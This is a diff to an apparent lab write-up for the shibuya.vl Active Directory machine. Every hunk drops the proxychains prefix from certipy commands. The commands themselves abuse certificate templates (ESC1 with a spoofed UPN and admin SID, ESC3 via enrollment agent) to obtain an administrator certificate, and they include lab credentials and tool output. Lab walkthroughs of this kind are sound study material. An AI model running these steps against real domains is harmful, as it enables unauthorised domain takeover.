@@ -499,7 +499,7 @@ $ certipy auth -pfx administrator.pfx -dc-ip $dc_ip
 Without `-sid`, the certificate has no SID and a patched DC refuses it
 
 ```
-$ proxychains4 -q certipy req -u Nigel.Mills -p Sail2Boat3 -dc-ip 10.10.81.2 -target shibuya.vl -ca shibuya-AWSJPDC0522-CA -template ShibuyaWeb -upn _admin -key-size 4096
+$ certipy req -u Nigel.Mills -p Sail2Boat3 -dc-ip 10.10.81.2 -target shibuya.vl -ca shibuya-AWSJPDC0522-CA -template ShibuyaWeb -upn _admin -key-size 4096
 Certipy v4.8.2 - by Oliver Lyak (ly4k)
 
 [*] Requesting certificate via RPC
@@ -522,7 +522,7 @@ Certipy v4.8.2 - by Oliver Lyak (ly4k)
 With `-sid` it works
 
 ```
-$ proxychains4 -q certipy req -u Nigel.Mills -p Sail2Boat3 -dc-ip 10.10.81.2 -target shibuya.vl -ca shibuya-AWSJPDC0522-CA -template ShibuyaWeb -upn _admin -sid S-1-5-21-87560095-894484815-3652015022-500 -key-size 4096
+$ certipy req -u Nigel.Mills -p Sail2Boat3 -dc-ip 10.10.81.2 -target shibuya.vl -ca shibuya-AWSJPDC0522-CA -template ShibuyaWeb -upn _admin -sid S-1-5-21-87560095-894484815-3652015022-500 -key-size 4096
 Certipy v4.8.2 - by Oliver Lyak (ly4k)
 
 [*] Requesting certificate via RPC
@@ -559,7 +559,7 @@ $ certipy req -u $username@$domain -p $password -dc-ip $dc_ip -target $dc_host -
 The ShibuyaWeb template was flagged for ESC1, ESC2 and ESC3. Here its certificate is used as an enrollment agent
 
 ```
-$ proxychains4 -q certipy req -u Nigel.Mills -p Sail2Boat3 -target-ip 10.10.106.81 -ca shibuya-AWSJPDC0522-CA -template ShibuyaWeb -key-size 4096
+$ certipy req -u Nigel.Mills -p Sail2Boat3 -target-ip 10.10.106.81 -ca shibuya-AWSJPDC0522-CA -template ShibuyaWeb -key-size 4096
 Certipy v4.8.2 - by Oliver Lyak (ly4k)
 
 [*] Requesting certificate via RPC
@@ -571,7 +571,7 @@ Certipy v4.8.2 - by Oliver Lyak (ly4k)
 ```
 
 ```
-$ proxychains4 -q certipy req -u Nigel.Mills -p Sail2Boat3 -ca shibuya-AWSJPDC0522-CA -target-ip 10.10.106.81 -template User -on-behalf-of _admin -pfx nigel.mills.pfx -key-size 4096
+$ certipy req -u Nigel.Mills -p Sail2Boat3 -ca shibuya-AWSJPDC0522-CA -target-ip 10.10.106.81 -template User -on-behalf-of _admin -pfx nigel.mills.pfx -key-size 4096
 Certipy v4.8.2 - by Oliver Lyak (ly4k)
 
 [*] Requesting certificate via RPC
@@ -583,7 +583,7 @@ Certipy v4.8.2 - by Oliver Lyak (ly4k)
 ```
 
 ```
-$ proxychains4 -q certipy auth -pfx _admin.pfx -domain shibuya.vl -username _admin -dc-ip 10.10.106.81
+$ certipy auth -pfx _admin.pfx -domain shibuya.vl -username _admin -dc-ip 10.10.106.81
 Certipy v4.8.2 - by Oliver Lyak (ly4k)
 
 [*] Using principal: _admin@shibuya.vl
